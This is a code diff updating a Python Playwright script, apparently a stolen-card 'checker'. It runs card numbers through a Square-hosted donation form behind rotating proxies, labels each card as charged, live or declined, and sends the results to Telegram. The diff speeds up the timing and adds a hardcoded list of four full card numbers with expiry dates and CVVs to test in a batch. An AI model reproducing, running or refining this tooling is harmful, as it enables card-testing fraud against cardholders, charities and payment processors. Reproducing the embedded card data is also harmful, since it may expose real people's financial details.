@@ -1,6 +1,6 @@
 #!/usr/bin/env python3
 # ============================================================
-#  sq_fast.py — v7.2 — submit first, nonce from response
+#  sq_fast.py — v7.3 — 11 fast proxies + 4 cards test
 # ============================================================
 
 import re, time, json, sys, asyncio, os
@@ -122,7 +122,7 @@ class ProxyFail(Exception):
     pass
 
 
-async def _wait_frame(page, url_part, timeout_s, poll_ms=150):
+async def _wait_frame(page, url_part, timeout_s, poll_ms=120):
     deadline = time.time() + timeout_s
     while time.time() < deadline:
         for f in page.frames:
@@ -132,7 +132,7 @@ async def _wait_frame(page, url_part, timeout_s, poll_ms=150):
     return None
 
 
-async def _wait_child_frame(frame, name_part, timeout_s, poll_ms=150):
+async def _wait_child_frame(frame, name_part, timeout_s, poll_ms=120):
     deadline = time.time() + timeout_s
     np = name_part.lower()
     while time.time() < deadline:
@@ -169,7 +169,7 @@ async def _fill_fast(frame, selector, value):
         return False
 
 
-async def _click_with_wait(frame, selectors, timeout_s=8.0, poll_s=0.25):
+async def _click_with_wait(frame, selectors, timeout_s=6.0, poll_s=0.15):
     deadline = time.time() + timeout_s
     while time.time() < deadline:
         for sel in selectors:
@@ -177,7 +177,7 @@ async def _click_with_wait(frame, selectors, timeout_s=8.0, poll_s=0.25):
                 loc = frame.locator(sel).first
                 if await loc.count() > 0:
                     try:
-                        await loc.click(timeout=2000, force=True)
+                        await loc.click(timeout=1500, force=True)
                         return True
                     except Exception:
                         pass
@@ -187,7 +187,7 @@ async def _click_with_wait(frame, selectors, timeout_s=8.0, poll_s=0.25):
     return False
 
 
-async def wait_donate_button(frame, timeout_s=15.0):
+async def wait_donate_button(frame, timeout_s=10.0):
     deadline = time.time() + timeout_s
     while time.time() < deadline:
         for sel in ['button[type="submit"]:has-text("Donate now")',
@@ -204,7 +204,7 @@ async def wait_donate_button(frame, timeout_s=15.0):
                         return loc
             except Exception:
                 continue
-        await asyncio.sleep(0.25)
+        await asyncio.sleep(0.15)
     return None
 
 
@@ -258,7 +258,7 @@ async def check_square_fast(card_full, debug=False, target_url=SQUARE_URL,
             await tg(line)
 
     if tg_updates:
-        await tg(f"🚀 square check v7.2\ncard: {card_full}\nproxy: {proxy_dict['server'] if proxy_dict else 'direct'}")
+        await tg(f"🚀 square check v7.3\ncard: {card_full}\nproxy: {proxy_dict['server'] if proxy_dict else 'direct'}")
 
     async with async_playwright() as pw:
         browser = await pw.chromium.launch(
@@ -380,18 +380,14 @@ async def check_square_fast(card_full, debug=False, target_url=SQUARE_URL,
                             aria = (await loc.get_attribute("aria-checked")) or ""
                             if "active" in cls.lower() or aria == "true":
                                 one_time_selected = True
-                                log("✓ one_time already selected")
                                 break
                         except Exception:
                             pass
                         await loc.click(timeout=2000, force=True)
-                        await give_frame.wait_for_timeout(300)
+                        await give_frame.wait_for_timeout(200)
                         one_time_selected = True
-                        log("✓ one_time clicked")
                         break
                 except Exception: continue
-            if not one_time_selected:
-                log("⚠ one_time not selected")
             await _t("one_time", t0)
 
             # amount
@@ -403,25 +399,15 @@ async def check_square_fast(card_full, debug=False, target_url=SQUARE_URL,
 
             # donate
             t0 = time.time()
-            donate_btn = await wait_donate_button(give_frame, 15.0)
+            donate_btn = await wait_donate_button(give_frame, 10.0)
             donate_clicked = False
             if donate_btn:
                 try:
                     await donate_btn.scroll_into_view_if_needed()
-                    await donate_btn.click(timeout=5000, force=True)
+                    await donate_btn.click(timeout=4000, force=True)
                     donate_clicked = True
-                    log("✓ donate clicked")
                 except Exception as e:
                     log(f"donate click err: {str(e)[:80]}")
-            else:
-                try:
-                    btns = await give_frame.evaluate(
-                        "() => Array.from(document.querySelectorAll('button')).map(b => b.innerText.trim())"
-                    )
-                    log(f"buttons in frame: {btns}")
-                    await tg(f"⚠ donate button not found\nbuttons: {str(btns)[:800]}")
-                except Exception:
-                    pass
             await _t("donate_click", t0, extra=f"(ok={donate_clicked})")
             if not donate_clicked:
                 await screenshot(page, "donate_fail")
@@ -433,7 +419,7 @@ async def check_square_fast(card_full, debug=False, target_url=SQUARE_URL,
             t0 = time.time()
             step2_ok = False
             try:
-                await give_frame.wait_for_function(STEP2_COND, timeout=15_000, polling=150)
+                await give_frame.wait_for_function(STEP2_COND, timeout=10_000, polling=100)
                 step2_ok = True
             except Exception: pass
             await _t("step2_wait", t0, extra=f"(ok={step2_ok})")
@@ -457,7 +443,7 @@ async def check_square_fast(card_full, debug=False, target_url=SQUARE_URL,
                 give_frame,
                 ['button[type="submit"]:has-text("Continue")',
                  'button:has-text("Continue")'],
-                timeout_s=8.0,
+                timeout_s=6.0,
             )
             await _t("continue_click", t0, extra=f"(ok={cont_clicked})")
             if not cont_clicked:
@@ -470,7 +456,7 @@ async def check_square_fast(card_full, debug=False, target_url=SQUARE_URL,
             t0 = time.time()
             step3_ok = False
             try:
-                await give_frame.wait_for_function(STEP3_COND, timeout=15_000, polling=150)
+                await give_frame.wait_for_function(STEP3_COND, timeout=10_000, polling=100)
                 step3_ok = True
             except Exception:
                 try:
@@ -484,7 +470,7 @@ async def check_square_fast(card_full, debug=False, target_url=SQUARE_URL,
                          'button:has-text("Continue")'],
                         timeout_s=4.0,
                     )
-                    await give_frame.wait_for_function(STEP3_COND, timeout=10_000, polling=150)
+                    await give_frame.wait_for_function(STEP3_COND, timeout=8_000, polling=100)
                     step3_ok = True
                 except Exception: pass
             await _t("step3_wait", t0, extra=f"(ok={step3_ok})")
@@ -497,14 +483,14 @@ async def check_square_fast(card_full, debug=False, target_url=SQUARE_URL,
             # address
             t0 = time.time()
             try:
-                await give_frame.select_option('select[name="country"]', "US", timeout=5000)
+                await give_frame.select_option('select[name="country"]', "US", timeout=4000)
             except Exception as e:
                 log(f"country select err: {e}")
             try:
                 await give_frame.wait_for_function("""() => {
                     const s = document.querySelector('select[name="state"]');
                     return s && s.options && s.options.length > 2;
-                }""", timeout=5000, polling=150)
+                }""", timeout=4000, polling=100)
             except Exception as e:
                 log(f"state options wait err: {e}")
             for sel, val in [('input[name="address1"]', address1),
@@ -518,14 +504,11 @@ async def check_square_fast(card_full, debug=False, target_url=SQUARE_URL,
                 try:
                     s = give_frame.locator(sel).first
                     if await s.count() > 0:
-                        await s.select_option(state, timeout=5000)
+                        await s.select_option(state, timeout=4000)
                         state_selected = True
-                        log(f"✓ state selected: {state}")
                         break
                 except Exception as e:
                     log(f"state select err ({sel}): {str(e)[:80]}")
-            if not state_selected:
-                log("⚠ state could not be selected")
 
             clicked_square = False
             for sel in ['input#square', 'label[for="square"]',
@@ -534,16 +517,14 @@ async def check_square_fast(card_full, debug=False, target_url=SQUARE_URL,
                 try:
                     loc = give_frame.locator(sel).first
                     if await loc.count() > 0:
-                        await loc.click(timeout=3000, force=True)
+                        await loc.click(timeout=2500, force=True)
                         clicked_square = True
-                        log(f"✓ square clicked via {sel}")
                         break
                 except Exception as e:
                     log(f"square click err ({sel}): {str(e)[:60]}")
             if not clicked_square:
                 try:
-                    await give_frame.check('input#square', timeout=3000)
-                    log("✓ square checked via check()")
+                    await give_frame.check('input#square', timeout=2500)
                 except Exception as e:
                     log(f"square radio err: {e}")
 
@@ -551,7 +532,7 @@ async def check_square_fast(card_full, debug=False, target_url=SQUARE_URL,
 
             # card iframe
             t0 = time.time()
-            card_frame = await _wait_child_frame(give_frame, "single-card", 10, poll_ms=150)
+            card_frame = await _wait_child_frame(give_frame, "single-card", 8, poll_ms=120)
             await _t("card_iframe", t0, extra=f"(found={bool(card_frame)})")
             if not card_frame:
                 await screenshot(page, "card_iframe_fail")
@@ -559,23 +540,23 @@ async def check_square_fast(card_full, debug=False, target_url=SQUARE_URL,
                 result["elapsed"] = round(time.time() - t_start, 2)
                 return result
 
-            # card fill
+            # card fill — slightly faster
             t0 = time.time()
 
-            async def type_card(selectors, value, delay=100):
+            async def type_card(selectors, value, delay=80):
                 for sel in selectors:
                     try:
                         loc = card_frame.locator(sel).first
                         if await loc.count() > 0:
                             await loc.click()
-                            await card_frame.wait_for_timeout(300)
+                            await card_frame.wait_for_timeout(200)
                             await page.keyboard.press("Control+A")
                             await page.keyboard.press("Delete")
-                            await card_frame.wait_for_timeout(200)
+                            await card_frame.wait_for_timeout(150)
                             await page.keyboard.type(value, delay=delay)
-                            await card_frame.wait_for_timeout(300)
+                            await card_frame.wait_for_timeout(200)
                             await page.keyboard.press("Tab")
-                            await card_frame.wait_for_timeout(800)
+                            await card_frame.wait_for_timeout(500)
                             return True
                     except Exception as e:
                         log(f"type_card {sel}: {str(e)[:60]}")
@@ -587,7 +568,7 @@ async def check_square_fast(card_full, debug=False, target_url=SQUARE_URL,
             ok3 = await type_card(['#cvv', 'input[name="cvv"]'], cv)
             log(f"card fill: number={ok1} exp={ok2} cvv={ok3}")
 
-            await card_frame.wait_for_timeout(1000)
+            await card_frame.wait_for_timeout(600)
             ok4 = await type_card(['#postalCode', 'input[name="postalCode"]', 'input[name="postal_code"]',
                                    'input[autocomplete="postal-code"]', 'input[placeholder*="postal" i]',
                                    'input[placeholder*="zip" i]', 'input[id*="postal" i]', 'input[id*="zip" i]'],
@@ -595,17 +576,16 @@ async def check_square_fast(card_full, debug=False, target_url=SQUARE_URL,
             log(f"card fill postal={ok4}")
             await _t("card_type", t0)
 
-            # wait 2s for SDK to compute state
-            await page.wait_for_timeout(2000)
+            await page.wait_for_timeout(1200)
 
-            # SUBMIT — on long (no nonce_wait before!)
+            # submit
             t0 = time.time()
             submitted = await _click_with_wait(
                 give_frame,
                 ['button[type="submit"]:has-text("Donate now")',
                  'button:has-text("Donate now")',
                  'button[type="submit"]'],
-                timeout_s=8.0,
+                timeout_s=6.0,
             )
             await _t("submit", t0, extra=f"(ok={submitted})")
             if not submitted:
@@ -614,13 +594,13 @@ async def check_square_fast(card_full, debug=False, target_url=SQUARE_URL,
                 result["elapsed"] = round(time.time() - t_start, 2)
                 return result
 
-            # response — wait for donate POST (SDK will send card-nonce first, then donate)
+            # response
             t0 = time.time()
-            deadline = time.time() + 60
+            deadline = time.time() + 45
             while time.time() < deadline:
                 if response_data["checkout_response"]:
                     break
-                await asyncio.sleep(0.25)
+                await asyncio.sleep(0.2)
             await _t("response_wait", t0,
                      extra=f"(got={'yes' if response_data['checkout_response'] else 'no'}, nonce={'yes' if captured['nonce'] else 'no'})")
 
@@ -668,11 +648,7 @@ async def check_square_fast(card_full, debug=False, target_url=SQUARE_URL,
                 if tg_updates:
                     console_str = "\n".join(console_logs[-10:])[:1000] if console_logs else "no console errors"
                     await tg(
-                        f"❌ no response\n"
-                        f"console: {console_str}\n"
-                        f"nonce: {'yes' if captured['nonce'] else 'no'}\n"
-                        f"req: {str(captured.get('nonce_request'))[:600]}\n"
-                        f"resp: {str(captured.get('nonce_response'))[:600]}"
+                        f"❌ no response\nconsole: {console_str}\nnonce: {'yes' if captured['nonce'] else 'no'}"
                     )
                 result.update({"ok": False, "status": "DECLINED",
                                "message": "no response captured"})
@@ -713,13 +689,42 @@ async def check_with_rotation(card_full, tg_updates=True):
                     "card": card_full, "elapsed": 0.0, "timings": {}}
 
 
+CARDS = [
+    "5168156052016679|06|2029|344",
+    "4628450031312573|11|2030|389",
+    "5124210050752273|12|2028|124",
+    "5219914615860267|09|2030|511",
+]
+
+
 async def main():
-    card = sys.argv[1] if len(sys.argv) > 1 else "4684510480735284|04|2030|897"
-    res = await check_with_rotation(card, tg_updates=True)
-    print(f"\n[RESULT] {res['status']} | {res['message']} | {res['elapsed']}s", flush=True)
-    print("[TIMINGS]:", flush=True)
-    for k, v in sorted(res["timings"].items(), key=lambda x: -x[1]):
-        print(f"   {k}: {v}s", flush=True)
+    cards = CARDS
+    if len(sys.argv) > 1:
+        cards = [sys.argv[1]]
+    results = []
+    for i, card in enumerate(cards, 1):
+        await tg(f"🚀 [card {i}/{len(cards)}] {card}")
+        try:
+            res = await check_with_rotation(card, tg_updates=True)
+        except Exception as e:
+            log(f"card {i} exc: {type(e).__name__}: {e}")
+            res = {"ok": False, "status": "ERROR", "message": f"{type(e).__name__}: {str(e)[:100]}",
+                   "card": card, "elapsed": 0.0, "timings": {}}
+        results.append((card[-4:], res))
+        emoji = {"CHARGE": "🔥", "LIVE": "💵", "DECLINED": "❌"}.get(res.get("status"), "?")
+        await tg(f"{emoji} {card} → {res.get('status')} | {res.get('message')} | {res.get('elapsed')}s")
+        print(f"\n[RESULT {i}] {res['status']} | {res['message']} | {res['elapsed']}s", flush=True)
+        for k, v in sorted(res.get("timings", {}).items(), key=lambda x: -x[1]):
+            print(f"   {k}: {v}s", flush=True)
+        if i < len(cards):
+            await asyncio.sleep(2)
+
+    summary_lines = ["=== FINAL SUMMARY ==="]
+    for l4, r in results:
+        summary_lines.append(f"• {l4}: {r.get('status')} | {r.get('message')} | {r.get('elapsed')}s")
+    summary = "\n".join(summary_lines)
+    log(summary)
+    await tg(summary)
 
 
 if __name__ == "__main__":
